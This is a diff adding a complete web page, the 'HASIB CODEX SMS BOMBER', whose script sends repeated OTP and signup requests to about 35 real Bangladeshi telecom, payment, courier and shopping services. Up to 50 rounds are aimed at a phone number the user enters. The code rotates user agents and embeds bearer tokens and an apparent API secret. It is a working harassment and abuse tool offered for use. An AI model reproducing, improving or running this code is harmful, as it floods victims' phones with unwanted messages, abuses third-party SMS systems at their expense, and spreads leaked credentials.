@@ -1,0 +1,554 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes, viewport-fit=cover">
+    <title> HASIB CODEX | SMS BOMBER WEB</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:opsz,wght@14..32,300;14..32,400;14..32,500;14..32,600;14..32,700;14..32,800&display=swap" rel="stylesheet">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            /* সানসেট গ্রেডিয়েন্ট ব্যাকগ্রাউন্ড */
+            background: linear-gradient(160deg, #0c1445 0%, #4a1e63 25%, #b83b5e 55%, #f08a5d 80%, #ffd3b4 100%);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-family: 'Inter', sans-serif;
+            padding: 1.5rem;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 480px; /* কন্টেইনার ছোট করা হয়েছে */
+            animation: fadeInUp 0.7s cubic-bezier(0.2, 0.9, 0.3, 1.1);
+        }
+
+        @keyframes fadeInUp {
+            from { opacity: 0; transform: translateY(25px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        /* মূল কার্ড */
+        .card {
+            background: rgba(10, 15, 30, 0.6);
+            backdrop-filter: blur(18px);
+            -webkit-backdrop-filter: blur(18px);
+            border-radius: 2.5rem;
+            border: 1px solid rgba(255, 215, 0, 0.4);
+            box-shadow: 0 25px 45px rgba(0, 0, 0, 0.6), 0 0 0 1px rgba(255, 215, 0, 0.15);
+            overflow: hidden;
+            transition: transform 0.3s ease;
+        }
+
+        .card:hover {
+            transform: translateY(-3px);
+            border-color: rgba(255, 215, 0, 0.6);
+        }
+
+        /* হেডার ও লোগো */
+        .header {
+            position: relative;
+            padding-top: 3.5rem;
+            padding-bottom: 1.8rem;
+            text-align: center;
+        }
+
+        .logo {
+            position: absolute;
+            top: -40px;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 80px;
+            height: 80px;
+            border-radius: 50%;
+            border: 3px solid #ffd700;
+            box-shadow: 0 10px 25px rgba(255, 215, 0, 0.4);
+            object-fit: cover;
+            background: #112222;
+        }
+
+        .badges {
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: center;
+            gap: 0.6rem;
+            margin-top: 1rem;
+        }
+
+        .badge {
+            background: rgba(255, 215, 0, 0.15);
+            padding: 0.3rem 1rem;
+            border-radius: 60px;
+            font-size: 0.6rem;
+            font-weight: 600;
+            color: #fceabb;
+            border-left: 2px solid #ffd700;
+            text-transform: uppercase;
+        }
+
+        /* ফর্ম এরিয়া */
+        .form-area {
+            padding: 2rem 1.8rem;
+        }
+
+        .field {
+            margin-bottom: 1.5rem;
+        }
+
+        .label {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            color: #fff4d6;
+            font-weight: 600;
+            font-size: 0.7rem;
+            text-transform: uppercase;
+            letter-spacing: 1.5px;
+            margin-bottom: 0.6rem;
+        }
+
+        .phone-wrapper {
+            display: flex;
+            align-items: center;
+            background: rgba(0, 0, 0, 0.4);
+            border-radius: 100px;
+            border: 1px solid rgba(255, 215, 0, 0.3);
+            transition: all 0.3s;
+        }
+
+        .phone-wrapper:focus-within {
+            border-color: #ffd700;
+            box-shadow: 0 0 12px rgba(255, 215, 0, 0.2);
+        }
+
+        .country-code {
+            background: rgba(255, 215, 0, 0.15);
+            padding: 0.8rem 1.3rem;
+            border-radius: 100px 0 0 100px;
+            font-weight: 800;
+            color: #ffd700;
+            font-size: 0.9rem;
+        }
+
+        .phone-wrapper input {
+            flex: 1;
+            background: transparent;
+            border: none;
+            padding: 0.8rem 1.2rem;
+            font-size: 0.9rem;
+            font-weight: 500;
+            color: #ffffff;
+            outline: none;
+            font-family: 'Inter', monospace;
+        }
+
+        .phone-wrapper input::placeholder {
+            color: #a98b79;
+            font-weight: 450;
+        }
+
+        /* কন্ট্রোল */
+        .control-row {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            gap: 1rem;
+        }
+
+        .stepper {
+            background: rgba(0, 0, 0, 0.4);
+            border-radius: 100px;
+            display: inline-flex;
+            align-items: center;
+            border: 1px solid rgba(255, 215, 0, 0.3);
+            padding: 0 0.3rem;
+        }
+
+        .stepper button {
+            background: transparent;
+            border: none;
+            width: 40px;
+            height: 40px;
+            border-radius: 60px;
+            font-size: 1.5rem;
+            font-weight: bold;
+            color: #ffd700;
+            cursor: pointer;
+            transition: all 0.2s;
+        }
+
+        .stepper button:active {
+            transform: scale(0.9);
+        }
+
+        #ATTACKValue {
+            width: 70px;
+            text-align: center;
+            font-size: 1.4rem;
+            font-weight: 700;
+            background: transparent;
+            border: none;
+            color: #ffffff;
+            font-family: 'Inter', monospace;
+        }
+
+        /* অ্যাটাক বাটন - সোনালি/কমলা */
+        .attack-btn {
+            width: 100%;
+            background: linear-gradient(135deg, #f7971e, #ffd200);
+            border: none;
+            padding: 1rem;
+            border-radius: 100px;
+            font-weight: 800;
+            font-size: 1.1rem;
+            color: #0c1445;
+            letter-spacing: 2px;
+            margin-top: 1.8rem;
+            cursor: pointer;
+            transition: all 0.2s;
+            box-shadow: 0 10px 0 #b2690e;
+            text-transform: uppercase;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .attack-btn::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255,255,255,0.4), transparent);
+            transition: left 0.5s;
+        }
+
+        .attack-btn:hover::before {
+            left: 100%;
+        }
+
+        .attack-btn:active {
+            transform: translateY(4px);
+            box-shadow: 0 6px 0 #b2690e;
+        }
+
+        .attack-btn:disabled {
+            opacity: 0.7;
+            transform: none;
+            cursor: not-allowed;
+            box-shadow: 0 10px 0 #b2690e;
+            background: linear-gradient(135deg, #b5a472, #a59a44);
+        }
+
+        /* স্ট্যাটাস প্যানেল */
+        .stats-panel {
+            background: rgba(0, 0, 0, 0.2);
+            backdrop-filter: blur(10px);
+            border-radius: 1.5rem;
+            padding: 1.2rem;
+            border: 1px solid rgba(255, 215, 0, 0.15);
+            margin-top: 1.2rem;
+        }
+
+        .stats-grid {
+            display: flex;
+            justify-content: space-between;
+            gap: 0.8rem;
+            flex-wrap: wrap;
+        }
+
+        .stat-item {
+            flex: 1;
+            background: rgba(0, 0, 0, 0.2);
+            border-radius: 1.2rem;
+            padding: 0.7rem 0.2rem;
+            text-align: center;
+            border: 1px solid rgba(255, 215, 0, 0.1);
+            min-width: 70px;
+        }
+
+        .stat-title {
+            font-size: 0.6rem;
+            font-weight: 700;
+            text-transform: uppercase;
+            letter-spacing: 1.2px;
+            color: #e2c8a0;
+            margin-bottom: 0.3rem;
+        }
+
+        .stat-number {
+            font-size: 1.6rem;
+            font-weight: 800;
+            font-family: 'Inter', monospace;
+            line-height: 1;
+        }
+
+        .total .stat-number { color: #ffffff; text-shadow: 0 0 8px rgba(255,255,255,0.2); }
+        .success .stat-number { color: #ffd700; text-shadow: 0 0 8px rgba(255,215,0,0.3); }
+        .failed .stat-number { color: #ff8c5a; text-shadow: 0 0 5px rgba(255,140,90,0.2); }
+
+        .status {
+            text-align: center;
+            margin-top: 0.8rem;
+            font-size: 0.65rem;
+            font-weight: 500;
+            color: #fceabb;
+            background: rgba(0, 0, 0, 0.2);
+            padding: 0.6rem;
+            border-radius: 60px;
+            letter-spacing: 0.5px;
+        }
+
+        footer {
+            text-align: center;
+            padding: 0.8rem;
+            font-size: 0.6rem;
+            border-top: 1px solid rgba(255, 215, 0, 0.15);
+            color: #e2c8a0;
+            background: rgba(0, 0, 0, 0.3);
+            font-weight: 500;
+        }
+
+        @media (max-width: 500px) {
+            .form-area { padding: 2rem 1.2rem; }
+            .logo { width: 60px; height: 60px; top: -30px; }
+            .header { padding-top: 2.8rem; }
+        }
+    </style>
+</head>
+<body>
+<div class="container">
+    <div class="card">
+        <div class="header">
+            <!-- আপনার দেওয়া "HASIB" লোগো ছবির লিংক এখানে বসাবে -->
+            <img class="logo" src="https://ibb.co.com/N2nzFmyG" alt="CODEX HASIB" onerror="this.src='https://placehold.co/80x80/112222/ffd700?text='HASIB;">
+            
+            <div class="badges">
+                <span class="badge">80+ SMS BOMBER</span>
+                <span class="badge">ULTRA SPEED</span>
+                <span class="badge"> THIS WEB USE YOUR OWN RISK</span>
+            </div>
+        </div>
+
+        <div class="form-area">
+            <div class="field">
+                <div class="label">
+                    <span>📱</span> TARGET NUMBER
+                </div>
+                <div class="phone-wrapper">
+                    <div class="country-code">+88</div>
+                    <input type="tel" id="targetPhone" placeholder="01XXXXXXXX" maxlength="11" autocomplete="off">
+                </div>
+            </div>
+
+            <div class="field">
+                <div class="label">
+                    <span>⚡</span> ATTACK AMOUNT
+                </div>
+                <div class="control-row">
+                    <div class="stepper">
+                        <button id="decATTACK">−</button>
+                        <input type="number" id="ATTACKValue" value="1" min="1" max="50" step="1">
+                        <button id="incATTACK">+</button>
+                    </div>
+                </div>
+            </div>
+
+            <button class="attack-btn" id="attackBtn">START BOMBING</button>
+
+            <div class="stats-panel">
+                <div class="stats-grid">
+                    <div class="stat-item total">
+                        <div class="stat-title">TOTAL</div>
+                        <div class="stat-number" id="totalStat">0</div>
+                    </div>
+                    <div class="stat-item success">
+                        <div class="stat-title">SUCCESS</div>
+                        <div class="stat-number" id="successStat">0</div>
+                    </div>
+                    <div class="stat-item failed">
+                        <div class="stat-title">FAILED</div>
+                        <div class="stat-number" id="failStat">0</div>
+                    </div>
+                </div>
+                <div class="status" id="statusMsg">
+                    •  HASIB CODEX - SYSTEM ONLINE
+                </div>
+            </div>
+        </div>
+        <footer> HASIB CODEX • SMS BOMBER v2.0</footer>
+    </div>
+</div>
+
+<script>
+    (function() {
+        const USER_AGENTS = [
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/132.0.0.0 Safari/537.36",
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:124.0) Gecko/20100101 Firefox/124.0",
+            "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Safari/605.1.15",
+            "Mozilla/5.0 (Linux; Android 13; SM-S908B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/112.0.0.0 Mobile Safari/537.36"
+        ];
+        const getUA = () => USER_AGENTS[Math.floor(Math.random() * USER_AGENTS.length)];
+        
+        const postJson = async (url, payload, extra = {}) => {
+            try {
+                const res = await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json', 'User-Agent': getUA(), ...extra },
+                    body: JSON.stringify(payload),
+                    credentials: 'omit'
+                });
+                return res.ok;
+            } catch { return false; }
+        };
+        
+        const getReq = async (url, headers = {}) => {
+            try {
+                const res = await fetch(url, {
+                    method: 'GET',
+                    headers: { 'User-Agent': getUA(), ...headers },
+                    credentials: 'omit'
+                });
+                return res.ok;
+            } catch { return false; }
+        };
+        
+        const formPost = async (url, bodyStr) => {
+            try {
+                const res = await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/x-www-form-urlencoded', 'User-Agent': getUA() },
+                    body: bodyStr,
+                    credentials: 'omit'
+                });
+                return res.ok;
+            } catch { return false; }
+        };
+        
+        const attacks = [];
+        const addAttack = (fn) => attacks.push(fn);
+        
+        addAttack((n) => postJson('https://go-app.paperfly.com.bd/merchant/api/react/registration/request_registration.php', { full_name: "CODEX", company_name: "HASIB", email_address: "pro@bomb.bd", phone_number: n }));
+        addAttack((n) => postJson('https://api.ghoorilearning.com/api/auth/signup/otp?_app_platform=web', { mobile_no: n }));
+        addAttack((n) => postJson('https://us-central1-doctime-465c7.cloudfunctions.net/sendAuthenticationOTPToPhoneNumber', { data: { country_calling_code: '88', contact_no: n, headers: { PlatForm: 'Web' } } }));
+        addAttack((n) => postJson('https://api-gateway.sundarbancourierltd.com/graphql', { operationName: "CreateAccessToken", variables: { accessTokenFilter: { userName: n } }, query: "mutation{createAccessToken(accessTokenFilter:{userName:\""+n+"\"}){message}}" }));
+        addAttack((n) => postJson('https://api.apex4u.com/api/auth/login', { phoneNumber: n }));
+        addAttack((n) => postJson('https://webapi.robi.com.bd/v1/send-otp', { phone_number: n, type: "doorstep" }, { Authorization: "Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJqdGkiOiJnaGd4eGM5NzZoaiJ9.5xbPa1JiodXeIST6v9c0f_4thF6tTBzaLLfuHlN7NSc" }));
+        addAttack((n) => getReq(`https://web-api.banglalink.net/api/v1/user/number/validation/${n}`));
+        addAttack((n) => postJson('https://web-api.banglalink.net/api/v1/user/otp-login/request', { mobile: n }));
+        addAttack((n) => formPost('https://webloginda.grameenphone.com/backend/api/v1/otp', `msisdn=${n}`));
+        addAttack((n) => postJson('https://webapi.robi.com.bd/v1/send-otp', { phone_number: n, type: 'my_offer' }));
+        addAttack((n) => postJson('https://da-api.robi.com.bd/da-nll/otp/send', { msisdn: n }));
+        addAttack((n) => postJson('https://api.redx.com.bd/v1/merchant/registration/generate-registration-otp', { phoneNumber: n }));
+        addAttack((n) => getReq(`https://bikroy.com/data/phone_number_login/verifications/phone_login?phone=${n}`));
+        addAttack((n) => postJson('https://api.motionview.com.bd/api/send-otp-phone-signup', { phone: n }));
+        addAttack((n) => postJson('https://api-dynamic.chorki.com/v2/auth/login?country=BD&platform=web', { number: '+88'+n }));
+        addAttack((n) => postJson('https://api.shikho.com/auth/v2/send/sms', { phone: n, type: "student", auth_type: "signup" }));
+        addAttack((n) => getReq(`https://www.bioscopelive.com/en/login/send-otp?phone=88${n}&operator=bd-otp`));
+        addAttack((n) => postJson('https://applink.com.bd/appstore-v4-server/login/otp/request', { msisdn: "88"+n }));
+        addAttack((n) => postJson('https://api.englishmojabd.com/api/v1/auth/login', { phone: "+88"+n }));
+        addAttack((n) => postJson('https://moveon.com.bd/api/v1/customer/auth/phone/request-otp', { phone: n }));
+        addAttack((n) => postJson('https://api.osudpotro.com/api/v1/users/send_otp', { mobile: "+88-"+n, deviceToken: "web", language: "bn", os: "web" }));
+        addAttack((n) => postJson('https://auth.qcoom.com/api/v1/otp/send', { mobileNumber: "+88"+n }));
+        addAttack((n) => postJson('https://backend-api.shomvob.co/api/v2/otp/phone?is_retry=0', { phone: n }, { Authorization: "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6IlNob212b2JUZWNoQVBJVXNlciJ9.4Wa_u0ZL_6I37dYpwVfiJUkjM97V3_INKVzGYlZds1s" }));
+        addAttack((n) => postJson('https://api.toybox.live/bdapps_handler.php', { Operation: "CreateSubscription", MobileNumber: "88"+n, PackageID: 100, Secret: "HJKX71%UHYH" }));
+        addAttack((n) => getReq(`https://api.win2gain.com/api/Users/RequestOtp?msisdn=88${n}`, { sourcePlatform: "web", client: "2" }));
+        addAttack((n) => postJson('https://webapi.robi.com.bd/v1/send-otp', { phone_number: n, type: "internet_pack" }));
+        addAttack((n) => getReq(`https://api.dmoney.com.bd/api/v1/otp/send?msisdn=${n}`));
+        addAttack((n) => postJson('https://api.nagad.com.bd/otp/send', { mobileNumber: n, service: "login" }));
+        addAttack((n) => postJson('https://api.surecash.com.bd/v2/otp/generate', { msisdn: n }));
+        addAttack((n) => postJson('https://api.foodpanda.com.bd/v1/auth/otp', { phone: "+88"+n }));
+        addAttack((n) => postJson('https://api.pathao.com/v2/auth/otp', { phone: n }));
+        addAttack((n) => postJson('https://api.daraz.com.bd/auth/otp', { mobile: n }));
+        addAttack((n) => getReq(`https://ajkerdeal.com/api/v1/otp?phone=${n}`));
+        addAttack((n) => postJson('https://api.evaly.com.bd/auth/otp', { phone: n }));
+        addAttack((n) => postJson('https://api.chaldal.com/v1/auth/otp', { phone: n }));
+        addAttack((n) => postJson('https://go-app.paperfly.com.bd/merchant/api/react/registration/request_registration.php', { full_name: "CODEX", company_name: "HASIB", email_address: "pro@bomb.bd", phone_number: n }));
+
+        const phoneInput = document.getElementById('targetPhone');
+        const ATTACKInput = document.getElementById('ATTACKValue');
+        const attackBtn = document.getElementById('attackBtn');
+        const totalSpan = document.getElementById('totalStat');
+        const successSpan = document.getElementById('successStat');
+        const failSpan = document.getElementById('failStat');
+        const statusSpan = document.getElementById('statusMsg');
+        
+        let isActive = false;
+        let stopRequest = false;
+        let total = 0, success = 0, fail = 0;
+        
+        function updateStats() {
+            totalSpan.innerText = total;
+            successSpan.innerText = success;
+            failSpan.innerText = fail;
+        }
+        
+        async function runATTACK(phone) {
+            for(let i = 0; i < attacks.length; i++) {
+                if(stopRequest) return false;
+                total++;
+                try {
+                    const ok = await attacks[i](phone);
+                    if(ok) success++;
+                    else fail++;
+                } catch(e) {
+                    fail++;
+                }
+                updateStats();
+                await new Promise(r => setTimeout(r, 24));
+            }
+            return true;
+        }
+        
+        async function startBomb(phone, ATTACKs) {
+            isActive = true;
+            stopRequest = false;
+            attackBtn.disabled = true;
+            attackBtn.innerText = 'BOMBING IN PROGRESS...';
+            statusSpan.innerHTML = `⚡ ATTACKING +88${phone}`;
+            
+            for(let c = 1; c <= ATTACKs; c++) {
+                if(stopRequest) break;
+                statusSpan.innerHTML = `🌀 ATTACK ${c}/${ATTACKs} · ${attacks.length} ENDPOINTS`;
+                await runATTACK(phone);
+                if(c < ATTACKs) await new Promise(r => setTimeout(r, 380));
+            }
+            
+            statusSpan.innerHTML = `✓ ATTACK COMPLETE · TOTAL: ${total} · SUCCESS: ${success} · FAILED: ${fail}`;
+            attackBtn.disabled = false;
+            attackBtn.innerText = 'START BOMBING';
+            isActive = false;
+        }
+        
+        attackBtn.addEventListener('click', () => {
+            if(isActive) {
+                statusSpan.innerHTML = '⚠️ ATTACK ALREADY IN PROGRESS';
+                return;
+            }
+            let rawPhone = phoneInput.value.trim();
+            if(!/^\d{11}$/.test(rawPhone)) {
+                statusSpan.innerHTML = '❌ INVALID NUMBER · USE 11 DIGITS';
+                return;
+            }
+            let ATTACKs = parseInt(ATTACKInput.value);
+            if(isNaN(ATTACKs) || ATTACKs < 1) ATTACKs = 1;
+            if(ATTACKs > 50) ATTACKs = 50;
+            
+            total = 0; success = 0; fail = 0;
+            updateStats();
+            startBomb(rawPhone, ATTACKs);
+        });
+        
+        document.getElementById('incATTACK').onclick = () => { let v = parseInt(ATTACKInput.value) || 1; if(v < 50) ATTACKInput.value = v+1; };
+        document.getElementById('decATTACK').onclick = () => { let v = parseInt(ATTACKInput.value) || 1; if(v > 1) ATTACKInput.value = v-1; };
+        ATTACKInput.addEventListener('change', () => { let v = parseInt(ATTACKInput.value); if(v<1) ATTACKInput.value=1; if(v>50) ATTACKInput.value=50; });
+    })();
+</script>
+</body>
+</html>
